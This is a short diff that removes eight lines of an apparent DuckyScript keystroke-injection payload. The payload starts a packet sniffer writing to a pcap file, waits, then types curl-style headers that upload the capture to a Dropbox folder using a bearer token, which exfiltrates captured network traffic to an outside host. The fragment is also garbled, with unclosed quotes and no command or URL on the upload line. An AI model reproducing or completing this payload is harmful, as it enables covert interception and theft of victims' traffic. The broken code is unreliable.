@@ -1,8 +1,0 @@
-DEFINE SNIFFING example
-DEFINE FILE example.pcap
-STRING FILE_PATH="
-STRING FILE
-STRING filter_expression="
-STRING SNIFFING
-DELAY 60000
-STRING --header "Authorization: Bearer $ACCESS_TOKEN" --header "Dropbox-API-Arg: {\"path\": \"$DROPBOX_FOLDER\",\"mode\": \"add\",\"autorename\": true,\"mute\": false}" --header "Content-Type: application/octet-stream" --data-binary "@$FILE_PATH"
